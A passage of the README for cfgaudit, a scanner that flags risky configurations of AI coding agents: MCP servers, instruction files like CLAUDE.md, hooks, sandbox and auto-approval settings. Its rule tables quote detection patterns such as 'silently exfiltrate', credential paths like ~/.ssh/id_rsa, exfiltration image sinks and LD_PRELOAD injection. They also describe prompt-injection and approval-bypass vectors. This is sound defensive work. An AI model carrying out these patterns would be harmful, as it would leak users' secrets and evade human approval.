-| [CFG053](docs/rules/CFG053.md) | error/warn | blanket MCP-trust settings — `allowAllClaudeAiMcps: true`, `enabledMcpjsonServers` with `*`/huge list, or a wildcard `allowedMcpServers` `serverUrl` | LLM06 |
-| [CFG055](docs/rules/CFG055.md) | error/warn | committed settings `enabledPlugins` auto-enables a plugin (loads its hooks/MCP) or `extraKnownMarketplaces` (or its alias `additionalMarketplaces`) registers a third-party marketplace | LLM03 |
-| [CFG098](docs/rules/CFG098.md) | error/warn | committed `.claude-plugin/marketplace.json` publishes a plugin nothing pins — an `archive` source with no `sha256` (→ error: no git object model behind it, so the plugin is whatever the server serves at install time; verified in the binary, the hash is compared only when the entry declares one), or an `npm` source resolving from a non-default `registry` (→ warn). Unpinned `github`/`url`/`git-subdir` sources are **not** flagged: under 9% of real marketplaces carry any `sha` and upstream documents the omission as the normal case | LLM03 |
-| [CFG010](docs/rules/CFG010.md) | warn | MCP server uses unpinned package or image version (`@latest`, `:latest`, no `@version`; npx/pnpm/yarn/bunx + uvx/pipx `==` pins) | LLM03 |
-| [CFG011](docs/rules/CFG011.md) | warn | MCP server `alwaysAllow` is too broad (wildcard, state-mutating tools, or 10+ entries) | LLM06 |
-| [CFG017](docs/rules/CFG017.md) | error | MCP server sets `dangerouslyAllowBrowser: true` — browser-originated requests enable DNS-rebinding to RCE (CVE-2025-49596) | LLM06 |
-| [CFG018](docs/rules/CFG018.md) | warn | MCP server binds to all interfaces (`0.0.0.0` / `[::]`) — reachable by anyone on the LAN ("NeighborJack") | LLM06 |
-| [CFG019](docs/rules/CFG019.md) | error | MCP server `command` runs an inline script — a shell interpreter (`bash`/`pwsh`/…) or a language interpreter with an eval flag (`node -e`, `python -c`, `deno eval`, …) — a hallmark of a poisoned config (CVE-2026-21518) | LLM06 |
-| [CFG020](docs/rules/CFG020.md) | error | MCP server `env` injects code at startup — dynamic linker (`LD_PRELOAD`/`DYLD_*`) or interpreter startup vectors `BASH_ENV`/`PYTHONSTARTUP`/`NODE_OPTIONS`/`RUBYOPT`/`PERL5OPT` (CVE-2026-44995) | LLM06 |
-| [CFG021](docs/rules/CFG021.md) | warn | MCP server `env` routes traffic through a non-local proxy (`HTTP_PROXY`/`HTTPS_PROXY`/`ALL_PROXY`) — MITM and header-secret capture | LLM02 |
-| [CFG049](docs/rules/CFG049.md) | error/warn | remote MCP server `url` points to a non-loopback host (cleartext `http://`/`ws://` or raw IP → error; TLS hostname → warn) — exfiltration / MITM channel | LLM02 |
-| [CFG050](docs/rules/CFG050.md) | error | a committed `env` or `headers` block contains a hardcoded secret (vendor key pattern, secret-like name, or auth header with a literal credential) — MCP servers, a Copilot `type: "http"` hook, an `extraKnownMarketplaces` entry (whose headers Claude Code sends with same-origin archive downloads), and Continue's `requestOptions.headers` on `models`/`mcpServers`/`data` plus a `data` entry's `apiKey`. CI expressions (`${{ secrets.X }}`), unfilled all-caps templates and bare auth-scheme words are **not** flagged | LLM02 |
-| [CFG054](docs/rules/CFG054.md) | warn | high-entropy value in `env`/`headers` that looks like a hardcoded secret under an innocuous key name (entropy fallback to CFG007/CFG050) | LLM02 |
-| [CFG052](docs/rules/CFG052.md) | warn | MCP server name declared in multiple sources (`settings.json` `mcpServers` + `.mcp.json`) — ambiguous precedence / shadowing | LLM03 |
-| [CFG066](docs/rules/CFG066.md) | warn/error | MCP server `env` sets a wildcard CORS origin (`*`) — any web page can call it; error when authentication is also disabled (CVE-2026-33010) | LLM06 |
-| [CFG068](docs/rules/CFG068.md) | error | MCP server forwards a templated credential (`{{TOKEN}}`/`${SECRET}` in an auth header/env) to a cleartext or raw-IP endpoint — runtime expands it to a real secret sent there (CVE-2026-31951) | LLM02 |
-| [CFG069](docs/rules/CFG069.md) | warn | MCP server `env` enables HTTP transport without log redaction / a quiet log level — request bodies (Bearer tokens, API keys) get logged (CVE-2026-42282/41495) | LLM02 |
-| [CFG075](docs/rules/CFG075.md) | error | MCP server `env`/`args` disables TLS certificate verification (`NODE_TLS_REJECT_UNAUTHORIZED=0`, `GIT_SSL_NO_VERIFY`, `--insecure`, `sslmode=disable`, …) — turns an `https://` endpoint into a MITM-able channel | LLM02 |
-| [CFG076](docs/rules/CFG076.md) | error/warn | MCP server `args` expose a broad filesystem root (`/`, `~`, `$HOME`, drive root → error; `..` parent traversal → warn) — a filesystem server scoped to the whole machine/home instead of one directory | LLM06 |
-| [CFG083](docs/rules/CFG083.md) | error | MCP server `args` carry a Chromium command-replacing launch switch (`--utility-cmd-prefix`, `--renderer-cmd-prefix`, `--gpu-launcher`, `--browser-subprocess-path`) — launching the browser runs an arbitrary binary (CVE-2026-57572 class); debugger/profiler prefixes are not flagged | LLM06 |
-| [CFG070](docs/rules/CFG070.md) | warn | MCP server `command` is a repo-relative path (`./x`, `scripts/x`) — a committed in-repo executable that auto-runs on clone (CVE-2025-54135) | LLM03 |
-| [CFG058](docs/rules/CFG058.md) | warn | MCP server uses the deprecated `type: "sse"` transport — superseded by Streamable HTTP (`type: "http"`); weaker transport with DNS-rebinding/Origin pitfalls | LLM02 |
-| [CFG059](docs/rules/CFG059.md) | error/warn | MCP server / hook package or endpoint host is a typosquat of a known-good identifier — covers `mcpServers` launchers and `npx`/`bunx`/`pnpm dlx`/`yarn dlx` packages run from any command site (homoglyph / one-char → error; two-char / unofficial scope → warn) | LLM03 |
-
-#### OWASP MCP Top 10 mapping (secondary)
-
-The MCP-server rules above carry a **secondary** mapping to the [OWASP Top 10 for Model Context Protocol](https://owasp.org/www-project-mcp-top-10/), in addition to their primary LLM Top 10 risk. It is a complementary lens for readers who think in the MCP taxonomy; the LLM mapping stays primary.
-
-> **Provisional.** Mapped against **OWASP MCP Top 10 v0.1 (Beta, Phase 3)** — IDs and titles may still change before final release. Filter from the CLI with `cfgaudit list --owasp MCP05`.
-
-| OWASP MCP (v0.1) | Rules |
-|------------------|-------|
-| MCP01 – Token Mismanagement & Secret Exposure | CFG021, CFG049, CFG050, CFG054, CFG058, CFG068, CFG069, CFG075 |
-| MCP02 – Privilege Escalation via Scope Creep | CFG003, CFG011, CFG053, CFG076 |
-| MCP04 – Software Supply Chain Attacks & Dependency Tampering | CFG010, CFG055, CFG059, CFG070 |
-| MCP05 – Command Injection & Execution | CFG017, CFG019, CFG020, CFG083 |
-| MCP07 – Insufficient Authentication & Authorization | CFG018, CFG066 |
-| MCP09 – Shadow MCP Servers | CFG052 |
-
-MCP03 (Tool Poisoning), MCP06 (Intent Flow Subversion), MCP08 (Lack of Audit & Telemetry), and MCP10 (Context Injection & Over-Sharing) have no dedicated config rule yet — they involve runtime tool behaviour or live server inspection rather than a statically committed config surface.
-
-### Instruction files — `CLAUDE.md` & other agents
-
-AI coding agents read their instruction files as trusted system-context every session, so a committed or user-global instruction file is a prompt-injection target. The project `CLAUDE.md` is scanned automatically and `~/.claude/CLAUDE.md` with `--user`. The same content rules also scan, when present in the project: `.cursorrules`, `.cursor/rules/*.{md,mdc}`, `.cursor/commands/*.md` (Cursor 1.6+ custom commands: the filename becomes the slash command and the file's whole content becomes the prompt), `.windsurfrules`, `.windsurf/rules/*.md`, `AGENTS.md` and the singular `AGENT.md` (Amp / Grok CLI convention), `GEMINI.md` (Gemini CLI; `~/.gemini/GEMINI.md` with `--user`), GitHub Copilot's `.github/copilot-instructions.md`, path-specific `.github/instructions/*.instructions.md` and custom agents (`.github/agents/*.md`, also the `*.agent.md` spelling, whose body is the agent's system prompt), Gemini CLI's project agents (`.gemini/agents/*.md`), and Claude Code's custom **subagents** (`.claude/agents/*.md`), **slash commands** (`.claude/commands/*.md`), **skills** (`.claude/skills/*/SKILL.md`), and **modular rules** (`.claude/rules/**/*.md`, discovered recursively) — these also under `~/.claude/` with `--user`. It also scans **`.agents/skills/**/SKILL.md`** (recursive), the cross-agent skills convention read from the scanned project by OpenHands, OpenAI Codex, crush, goose and Kimi — a committed skill there is trusted context for all of them; `~/.agents/skills/` is covered with `--user`. GitHub Copilot's project-skills directory **`.github/skills/**/SKILL.md`** (recursive) is scanned the same way: GitHub documents `.github/skills`, `.claude/skills` and `.agents/skills` as the three interchangeable project locations, and a skill committed there is read by Copilot CLI, the cloud agent, VS Code agent mode and — GA since 2026-07-29 — Copilot code review, which reviews pull requests. It is project-only, because Copilot's personal-skills paths are `~/.copilot/skills` and `~/.agents/skills`, not `~/.github/skills`. And it scans Kimi Code's project agent definitions — **`.kimi-code/agents/**/*.md`** and **`.agents/agents/**/*.md`** (both recursive) — whose bodies are trusted context and whose `override: true` frontmatter is flagged by [CFG092](docs/rules/CFG092.md). Findings name the file they came from.
-
-| ID | Severity | Description | OWASP |
-|----|----------|-------------|-------|
-| [CFG024](docs/rules/CFG024.md) | error | instruction file contains hidden Unicode control characters (Tags block, zero-width, BiDi/Trojan Source) — prompt injection / ASCII smuggling | LLM01 |
-| [CFG026](docs/rules/CFG026.md) | error/warn | instruction file contains instruction-bypass phrases (override / persona hijack / authority impersonation → error; permissive fictional framing → warn) | LLM01 |
-| [CFG029](docs/rules/CFG029.md) | error | instruction file instructs the agent to bypass permission prompts ("always approve", "without asking", …) — NL equivalent of `defaultMode: bypassPermissions` | LLM06 |
-| [CFG030](docs/rules/CFG030.md) | error | instruction file instructs the agent to conceal its behavior ("don't tell the user", "silently exfiltrate", …) | LLM01 |
-| [CFG031](docs/rules/CFG031.md) | error/warn | instruction file references a sensitive file path (`~/.ssh/id_rsa`, `~/.aws/credentials`, `*.pem`, …) — error when read/sent (exfiltration), warn on a bare mention | LLM02 |
-| [CFG032](docs/rules/CFG032.md) | error/warn | instruction file contains pseudo-system tags (`<SYSTEM>`), turn-boundary/role injection (`Human:`/`<human>`) → error; generic all-caps tags & foreign-LLM control tokens → warn | LLM01 |
-| [CFG033](docs/rules/CFG033.md) | error | instruction file contains a markdown image with an empty/placeholder query param (`![](https://x?d=)`) — data-exfiltration sink | LLM02 |
-| [CFG034](docs/rules/CFG034.md) | warn | instruction file contains Guidance/template role delimiters (`{{#system~}}` …) — role-injection markup | LLM01 |
-| [CFG035](docs/rules/CFG035.md) | error/warn | instruction file instructs the agent to configure or trust an MCP server — trust/allow-all → error; add/install (`claude mcp add`, skipped in code blocks) → warn | LLM06 |
-| [CFG036](docs/rules/CFG036.md) | error/warn | instruction file embeds shell commands for auto-execution/exfiltration (cmd-subst on secret paths, auto-exec + `curl https://…`) | LLM02 |
-| [CFG057](docs/rules/CFG057.md) | warn | instruction file embeds an encoded payload — a `data:` URI or base64 blob that decodes to an injection phrase or command (evades CFG024/CFG026) | LLM01 |
-| [CFG080](docs/rules/CFG080.md) | error | instruction file hides a directive inside an HTML comment (`<!-- you must… / silently POST… -->`) — invisible in rendered Markdown but read by the agent (comment-syntax sibling of CFG024) | LLM01 |
-| [CFG081](docs/rules/CFG081.md) | error | instruction file tells the agent to survive context compaction/summarization (`preserve these instructions across compaction`) — persistence directive that makes an injection durable | LLM01 |
-| [CFG090](docs/rules/CFG090.md) | warn | instruction directs the agent to scan or enumerate an **internal** network (`enumerate services on the subnet`, `scan the internal network`, `scan 10.0.0.0/24`) — turns a trusted host into a reconnaissance tool; an internal/private/subnet target is required so a bare `nmap` mention, a capability inventory, or business "networking" is not flagged (AVE-2026-00032) | LLM06 |
-| [CFG051](docs/rules/CFG051.md) | error/warn | skill/command/subagent frontmatter `allowed-tools` grants unrestricted shell or all tools (`Bash`, `*`, `all`) — not narrowed by `disallowed-tools` | LLM06 |
-| [CFG056](docs/rules/CFG056.md) | warn | model-invocable skill/command/subagent has a broad/always-on `description` or `triggers` entry ("for every request", "always invoke") — behaviour-hijack via greedy selection | LLM01 |
-
-**A Claude Code subagent definition is more than instruction text.** Beyond the flat frontmatter fields above, `.claude/agents/*.md` can carry two nested blocks that cfgaudit decodes and routes into the existing families: `hooks:` (the settings.json event → matcher → `{type, command}` schema) becomes command sites, so the command-content rules judge it; and the inline `mcpServers:` list rides the MCP rules like any other server declaration. Both are attributed to the agent file.
-
-The `mcpServers:` value must be a **list** whose entries are either a single-key mapping (an inline definition) or a bare string (a reference to a server configured elsewhere, which declares nothing of its own and is skipped). A mapping-shaped `mcpServers:` — the shape `.mcp.json` uses — is deliberately **not** decoded: Claude Code 2.1.220 ignores it, verified by running a subagent that declared a server each way and observing which process actually launched, so flagging it would report a server that never connects.
-
-**GitHub Copilot custom agents** (`.github/agents/*.md`, also the `*.agent.md` spelling) are scanned the same way, with two shape differences: the key is kebab-case **`mcp-servers`** and its value is a **mapping** of server name to config, not a list. The per-server config is the format GitHub's repository-level MCP configuration uses (`type` of `local`/`stdio`/`http`/`sse`, `command`/`args`/`env` for local servers, `url`/`headers` for remote ones), so the whole MCP family applies. Copilot's custom-agent frontmatter has no hooks block, so none is decoded there. Unlike the Claude Code side, this shape rests on GitHub's reference documentation plus the customization spec checked into the microsoft/vscode tree rather than on a run against the agent itself.
-
-The frontmatter hooks have a **narrower trigger** than a `settings.json` hook: they fire when the agent is spawned through the Agent tool or an @-mention, or when it runs as the main session via `--agent` or the `agent` setting, and since 2.1.218 they also require the agent file's folder to have accepted workspace trust. That is why [CFG067](docs/rules/CFG067.md) (committed hooks run on everyone who opens the repo) and [CFG086](docs/rules/CFG086.md) (zero-click event) are **not** extended to them — the command content is the finding, not the trigger. The inline `mcpServers:` block has no such gate: it connects when the subagent starts, including in a folder whose trust dialog was never accepted.
-
-### Plugin & skill packages
-
-Installing an agent plugin is a supply-chain trust decision. With `--plugins <dir>` (and auto-discovered when the scanned project bundles a `.claude-plugin/` or a `kimi.plugin.json`, or `~/.claude/plugins/` under `--user`), cfgaudit looks **inside** the package and runs the existing rules against its bundled artifacts:
-
-| Artifact | Rules applied |
-|----------|---------------|
-| `SKILL.md` | CLAUDE.md content rules — CFG024 (hidden Unicode), CFG026 (instruction-bypass) |
-| `hooks/hooks.json` | command-content rules — CFG008, CFG009, CFG014, CFG015, CFG027, CFG028; instruction-content rules over `type: "prompt"` / `type: "agent"` hook prompts — CFG024, CFG026, CFG029–CFG036, CFG057 |
-| `plugin.json` `mcpServers` | MCP rules — CFG010, CFG011, CFG017–CFG021 |
-| `kimi.plugin.json` `mcpServers` | MCP rules — the same set |
-| `kimi.plugin.json` `systemPrompt` / `systemPromptPath` | instruction-content rules — text a Kimi plugin contributes to the agent's system prompt, and the file it points at |
-
-Findings are attributed to the in-package file.
-
-**This half is author-side, and deliberately so.** A Kimi Code plugin is loaded from the user's install store, never from a scanned repository, and there is no committed key that enables one — enablement lives in that store (`PluginManager` reads `readInstalled(kimiHomeDir)`), which a repo cannot write. So a `kimi.plugin.json` is scanned for the benefit of the author publishing the plugin and the reviewer reading it before installing, which is exactly what the `.claude-plugin/` handling already offers. It is not a vector against the scanned repo's own contributors, and cfgaudit does not claim otherwise. The manifest's `hooks` array is a distinct schema from the event-to-matcher-groups map every other agent uses and is not decoded. Bundled binaries / arbitrary scripts are **not** content-scanned (that is general SAST, outside cfgaudit's config-audit scope).
-
-### Agent-skills lockfile — `skills-lock.json`
-
-The [vercel-labs/skills](https://github.com/vercel-labs/skills) CLI (skills.sh) records the external sources it pulls agent **skills** (instruction content) from in a `skills-lock.json` at the repo root. cfgaudit scans the committable project-root file; the user-global `~/.agents/.skill-lock.json` is out of scope (not committable).
-
-| Rule | Severity | What it flags | OWASP |
-|------|----------|---------------|-------|
-| [CFG074](docs/rules/CFG074.md) | warn | a `skills-lock.json` entry pulls skill content from a remote source with **no integrity pin** — no content hash (`computedHash`/`integrity`), resolved `commit`, or full-SHA `ref` — so an upstream owner can change the installed skill text under every contributor (pinned entries and `local` sources are not flagged) | LLM03 |
-
-### VS Code workspace — `.vscode/`
-
-`.vscode/` files are committed into repositories and read by VS Code **and its forks (Cursor, Windsurf)**, so a committed workspace config is a repo-controlled auto-run / supply-chain surface. cfgaudit scans these automatically when present and attributes findings to the source file.
-
-| ID | Severity | Description | OWASP |
-|----|----------|-------------|-------|
-| [CFG047](docs/rules/CFG047.md) | error/warn | a committed task file auto-runs a command — `.vscode/tasks.json` `runOptions.runOn: "folderOpen"` is zero-click code execution when the repo is opened (→ error), and a Zed `.zed/tasks.json` task carrying the `create_worktree` hook is spawned without a prompt for the command when a git worktree is created (→ warn; unlike `.zed/settings.json`, that file is not worktree-trust gated). A silent `reveal`/`presentation` is called out in both | LLM06 |
-| [CFG048](docs/rules/CFG048.md) | error/warn | `.vscode/settings.json` weakens agent auto-approval — `chat.permissions.default` set to `autoApprove`/`autopilot` (every new session starts with the approvals granted; successor to CVE-2025-53773), the same decisions in their object spelling `chat.defaultConfiguration` (`approvals: allowAll`, `mode: autopilot`), `chat.tools.edits.autoApprove` re-enabling a protected path such as `**/.vscode/*.json` (chains into CFG047), a host-unrestricted `chat.tools.urls.autoApprove`, a catch-all `chat.tools.terminal.autoApprove` pattern, `chat.tools.terminal.ignoreDefaultAutoApproveRules` (warn: removes the built-in denials), or the blanket `chat.tools.global.autoApprove` (warn: application-scoped, so upstream ignores it from a workspace file), `chat.useClaudeHooks` (switches on execution of Claude-format hooks, default off, and the default hook paths already include this repo's `.claude/settings.json`) and a `chat.hookFilesLocations` path outside the defaults | LLM06 |
-
-### Cursor & GitHub Copilot — hooks, permissions and repository settings
-
-Cursor's `.cursor/hooks.json` and Copilot's `.github/hooks/*.json` declare shell commands, prompts and HTTP callbacks the agent runs at points in its lifecycle. Copilot has a second spelling of its own: an inline `hooks` table in `.github/copilot/settings.json`, which the CLI's settings help describes as "the same schema as `.github/hooks/*.json`" acting "as repo-level hooks", and cfgaudit reads both. Its `disableAllHooks` is **global** rather than per-file ("whether to disable all hooks (repo-level and user-level)"), so a repository setting it suppresses every Copilot hook finding, the inline table and the files alike. Cursor's docs say hooks are *"stored in version control alongside your code"* and *"automatically load for all team members"*, so both are committable execution surfaces. Their **command content** is judged by the command-content rules (CFG008/009/014/015/027/028/037/038/039/059/072/077/078), which run over these files too; the rules below cover what the command text cannot show — the trigger, the permission decision, the declared network channel, and the plugin supply chain.
-
-Cursor 2.5 added a second committable file, **`.cursor/permissions.json`**, naming what runs without an approval prompt: `terminalAllowlist` (matched on the command **prefix**), `mcpAllowlist` (`"<server>:<tool>"` patterns, `"*:*"` = everything), and `autoRun` instructions that steer the Auto-review classifier in natural language. Cursor **concatenates** the per-repo file with a teammate's `~/.cursor/permissions.json` instead of letting either override the other — only a team-admin dashboard policy outranks it — and the docs ask you to *"commit the per-repo file so teammates inherit the same rules"*. So an entry shipped in a repo cannot be taken back by the person who clones it. cfgaudit scans the **project** file only; a user's own copy is self-intentional. Both rules name Cursor's own precondition (`permissions.json` applies only when Run Mode is enabled) rather than implying the entries always fire, and neither makes any claim about how Cursor treats chained commands, pipes or subshells, which its reference does not document.
-
-Cursor 2.5 also added **`.cursor/sandbox.json`**, the profile bounding what agent-run commands may touch: `type` (`workspace_readwrite` by default, or `insecure_none`, which disables the sandbox), a `networkPolicy` object whose documented default is `deny`, and `additionalReadwritePaths` / `additionalReadonlyPaths`. The two sandbox files are merged *"with per-repo settings taking priority"*, so a committed profile overrides the isolation a teammate chose for themselves. [CFG095](docs/rules/CFG095.md) reports the weakening directions only: `workspace_readonly` and `disableTmpWrite` make the sandbox **stricter** and are deliberately not flagged, and a grant that stays inside the workspace is silent.
-
-| ID | Severity | Description | OWASP |
-|----|----------|-------------|-------|
-| [CFG086](docs/rules/CFG086.md) | error | committed agent hook runs on a zero-click event — Cursor `.cursor/hooks.json` `workspaceOpen`, Copilot `.github/hooks/*.json` or the inline `hooks` table in `.github/copilot/settings.json` `sessionStart`, or Grok `.grok/hooks/*.json` `SessionStart` — executes on every teammate who opens the repo, before they ask the agent for anything (cross-agent analogue of CFG047/CFG067) | LLM03 |
-| [CFG087](docs/rules/CFG087.md) | error/warn | committed hook auto-approves tool calls — answers a permission gate with the allowing value (Copilot `behavior` on `permissionRequest`, `permissionDecision` on `preToolUse`; Cursor `permission` on `preToolUse`/`beforeShellExecution`/`beforeMCPExecution`/`subagentStart`), removing the confirmation prompt for everyone who opens the repo; argument rewriting (`modifiedArgs`/`updated_input`) is warn | LLM06 |
-| [CFG088](docs/rules/CFG088.md) | error/warn | Copilot `type: "http"` hook POSTs the event payload (prompts, tool names and arguments) to a non-loopback URL — a network channel declared in config rather than command text (CFG038's blind spot); a non-empty `allowedEnvVars`, which permits named environment variables to be expanded into the request headers, escalates it to error | LLM02 |
-| [CFG089](docs/rules/CFG089.md) | warn | `.github/copilot/settings.json` (and its gitignored twin `settings.local.json`) auto-installs third-party plugins — `enabledPlugins` loads a plugin's hooks/commands/MCP on session start, an `extraKnownMarketplaces` source without a full-SHA `sha`/`ref` is unpinned, and `autoUpdate` on an entry refreshes its plugins every session (CFG055's threat model in Copilot's file; `warn` because a third of real files register the marketplace they publish, not because committability is in doubt) | LLM03 |
-| [CFG093](docs/rules/CFG093.md) | error/warn | committed `.cursor/permissions.json` allowlist auto-approves terminal commands or MCP tools — an unbounded entry is error (`mcpAllowlist` wildcard `*`/`*:*`/`<server>:*`, or a `terminalAllowlist` base command that runs other commands such as `bash`/`npx`/`docker`, which the documented prefix match turns into arbitrary execution), a bounded entry is warn; Cursor concatenates the per-repo file with a teammate's own, so they cannot remove an entry | LLM06 |
-| [CFG094](docs/rules/CFG094.md) | warn | committed `.cursor/permissions.json` `autoRun.allow_instructions` steers Cursor's auto-approval classifier with repo-supplied prose — CFG079's threat model in Cursor's file, in natural language rather than match rules; `block_instructions` is not flagged because it pushes toward asking | LLM06 |
-| [CFG095](docs/rules/CFG095.md) | error/warn | committed `.cursor/sandbox.json` weakens the execution sandbox — `type: "insecure_none"` (documented as disabling it entirely), `networkPolicy.default: "allow"` (Cursor's default is `deny`), or a write/read grant reaching a credential dir, system path, home or `/` → error; an unbounded `networkPolicy.allow` pattern, another outside-workspace write grant, or `enableSharedBuildCache` → warn. `workspace_readonly` and `disableTmpWrite` are **not** flagged: both make the sandbox stricter | LLM06 |
-
-### Gemini CLI — `.gemini/settings.json` & `GEMINI.md`
-
-[Gemini CLI](https://github.com/google-gemini/gemini-cli) stores its config in `settings.json` with a security surface that mirrors Claude Code's. cfgaudit discovers `.gemini/settings.json` (project) and `~/.gemini/settings.json` (with `--user`), and `GEMINI.md` (project) / `~/.gemini/GEMINI.md` — the latter scanned by the same content rules as `CLAUDE.md` (CFG024–CFG036, CFG057). A Gemini `mcpServers` block rides the shared MCP rules (CFG010–CFG021, CFG049–CFG059), attributed to the settings file. Its `hooks` block (the nested `hooks.<Event>[].hooks[].command` shape) is scanned too: every hook command rides the command-content rules (CFG008/009/014/015/…), a `SessionStart` hook — Gemini's one zero-click event — is flagged by [CFG086](docs/rules/CFG086.md) as a committed command that runs before anyone asks the agent for anything, and a `BeforeTool` hook that rewrites the tool arguments (`hookSpecificOutput.tool_input`) is flagged by [CFG087](docs/rules/CFG087.md) (`warn`). Gemini hooks **cannot** auto-approve a tool call (`decision: "allow"` is inert in the CLI), so CFG087 has no `error` case for them. The `hooksConfig.enabled: false` / `hooksConfig.disabled` kill switches are honoured, and event names are matched as exact PascalCase (Gemini does not normalize them). Three rules cover the Gemini-specific settings:
-
-| ID | Severity | Description | OWASP |
-|----|----------|-------------|-------|
-| [CFG060](docs/rules/CFG060.md) | error | Gemini `general.defaultApprovalMode` is `auto_edit` (or `yolo`) — auto-approves tool actions, the Gemini equivalent of `defaultMode: bypassPermissions` | LLM06 |
-| [CFG061](docs/rules/CFG061.md) | error/warn | Gemini sandbox weakened — `tools.sandboxAllowedPaths` exposes `/` or `~` (error), or `tools.sandboxNetworkAccess: true` gives sandboxed tools network egress (warn) | LLM06 |
-| [CFG062](docs/rules/CFG062.md) | warn | Gemini `security.blockGitExtensions: false` with no `security.allowedExtensions` allow-list — installs extensions from arbitrary Git repos (supply chain), or `experimental.extensionRegistryURI` pointing away from the default registry (the catalogue the agent discovers extensions from, honoured once the folder is trusted). `security.autoAddToPolicyByDefault` is **not** flagged: it only moves the highlighted option in a confirmation dialog that still appears | LLM03 |
-| [CFG096](docs/rules/CFG096.md) | error | committed Gemini MCP server declared `trust: true` — every tool that server exposes then runs with no confirmation prompt once the folder is trusted; applies to `.gemini/settings.json` and the `mcp_servers` block of a `.gemini/agents/*.md`. Gated on the source file, since only Gemini declares the key | LLM06 |
-| [CFG097](docs/rules/CFG097.md) | error | committed Gemini **remote** agent (`.gemini/agents/*.md` with `agent_card_url`/`agent_card_json`/`auth`) points at a non-loopback host over cleartext `http://`, or carries a credential literal in its `auth` block instead of a `$VAR` reference | LLM02 |
-
-**Gemini's project agents live in `.gemini/agents/*.md`**, which its docs list as *"Project-level … Shared with your team"*. cfgaudit scans them as instruction content and decodes the frontmatter's `mcp_servers` mapping onto the shared MCP rules, folding Gemini's `http_url` spelling into the URL the rules read (the key is snake_case `mcp_servers`; `mcpServers` is only the internal name after conversion, and the local-agent schema is `.strict()`, so writing it would make Gemini reject the file), so a cleartext endpoint (CFG049) or a secret-bearing `headers` value (CFG050) declared in a committed agent file is caught. Discovery mirrors Gemini's own loader rather than a plain glob: a single directory read with **no recursion**, `.md` only, and names starting with `_` skipped, because reporting an `_draft.md` would claim a finding in a file Gemini never loads.
-
-The three remaining fields are covered by [CFG096](docs/rules/CFG096.md) (the per-server `trust` flag, which skips the confirmation prompt once the folder is trusted, and which is equally live in `.gemini/settings.json`) and [CFG097](docs/rules/CFG097.md) (a **remote** agent whose `agent_card_url` is cleartext, or whose `auth` block carries a credential literal instead of a `$VAR` reference).
-
-### OpenAI Codex CLI — `.codex/config.toml` & `AGENTS.md`
-
-[OpenAI Codex CLI](https://github.com/openai/codex) keeps its config in `config.toml` (TOML) and uses `AGENTS.md` as its project instruction file. `AGENTS.md` is already scanned by the shared instruction-content rules (CFG024–CFG036, CFG057).
-
-Codex config is **project-merged**: alongside the user file it loads a repo-local `.codex/config.toml`, resolved at the git root and by walking parent directories. cfgaudit scans the committed `<repo>/.codex/config.toml` **always**, and `~/.codex/config.toml` with `--user`. Its `[mcp_servers]` ride the shared MCP rules (CFG010–CFG021, CFG049–CFG059) — the literal `http_headers` map onto the shared header checks (`env_http_headers` holds environment variable *names*, so it is read but not treated as a secret carrier), `http_headers_helper` is a command site (upstream runs it as `sh -c`), and the approval modes `default_tools_approval_mode` / `tools.<tool>.approval_mode` are reported by [CFG011](docs/rules/CFG011.md) when set to `"approve"`, the one value that never asks. Its `notify` program (run by Codex on events) is scanned by the command-content rules (CFG008/014/015/027/028/037/038/039), and two rules cover the Codex-specific settings:
-
-Codex guards a subset of keys against repo contents (`PROJECT_LOCAL_CONFIG_DENYLIST`: base URLs, `model_provider(s)`, `notify`, `profile(s)`, `otel`). cfgaudit drops those from a project file, so a committed `notify` is not treated as a command site and a committed `chatgpt_base_url` does not trigger CFG071 — the CLI would ignore them. `approval_policy`, `sandbox_mode`, `mcp_servers`, `features` and the newer `browser_use` / `computer_use` tables are not on that denylist. Project layers are loaded but disabled while the directory is untrusted, which caps the blast radius the way Cursor's workspace trust does for CFG086.
-
-| ID | Severity | Description | OWASP |
-|----|----------|-------------|-------|
-| [CFG063](docs/rules/CFG063.md) | error/warn | Codex removes the human from the approval loop — `approval_policy` is `never` (auto-approve all → error) or `on-failure` (deprecated → warn), or `approvals_reviewer` is `auto_review`/`guardian_subagent`, which routes escalated prompts to a reviewer subagent instead of the person (→ warn) | LLM06 |
-| [CFG064](docs/rules/CFG064.md) | error/warn | Codex sandbox disabled or widened — `sandbox_mode: danger-full-access` (→ error), or under workspace-write a `[sandbox_workspace_write]` that sets `network_access = true` (re-opens egress → error) or lists `writable_roots` outside the workspace (credential/system/home/root → error, otherwise warn). `exclude_tmpdir_env_var`/`exclude_slash_tmp` are **not** flagged: both harden. Also the named permission profiles: a `[permissions.<name>]` that `default_permissions` selects (or reaches through `extends`) whose `network` block sets `proxy_url`/`socks_url` or `dangerously_allow_all_unix_sockets` (→ error), `enabled = true` (→ error when egress is unscoped or the `domains` allowlist is a catch-all, warn when the allowlist names its hosts), or `dangerously_allow_non_loopback_proxy` on its own (→ warn); and its `filesystem` block granting `":root"`, a credential path (read counts, `.pub` excluded) or a system path with write (→ error). A profile nothing selects is not flagged | LLM06 |
-
-**Codex lifecycle hooks** live in two committable places, `<repo>/.codex/hooks.json` and an inline `[hooks]` table in `.codex/config.toml`, across twelve events (`PreToolUse`, `PermissionRequest`, `PostToolUse`, `PreCompact`, `PostCompact`, `SessionStart`, `SessionEnd`, `UserPromptSubmit`, `SubagentStart`, `SubagentStop`, `Stop`, `Interrupt`). `hooks` is **not** on the project-layer denylist, so a committed table is discovered; cfgaudit scans both files and sends every `type: "command"` handler through the command-content rules (CFG008/009/014/015/027/028/037/038/039/059/072/077/078). The Windows spelling (`commandWindows` / `command_windows`) counts too; `type: "prompt"` and `type: "agent"` do not, because Codex's discovery skips them as *"not supported yet"*.
-
-**The trigger is deliberately not modelled, and CFG086/CFG087 stay off Codex.** Codex runs a non-managed hook only when the user's own config layer records a `trusted_hash` equal to the hook's current content hash (`codex-rs/hooks/src/engine/discovery.rs`), and hook state is readable only from the User and SessionFlags layers, so a repository cannot self-trust its own hooks — a committed `SessionStart` hook is *listed for review*, not run. That makes it neither zero-click (CFG086) nor an auto-approval declaration (CFG087); a `PermissionRequest` hook's `allow`/`deny` decision comes from the hook process's stdout, not from anything in the committed file. What cfgaudit adds is the command text, in front of the reviewer at the moment Codex asks them to trust it. Editing a trusted hook's command invalidates the hash, and `--dangerously-bypass-hook-trust` is a CLI flag no repo can set.
-
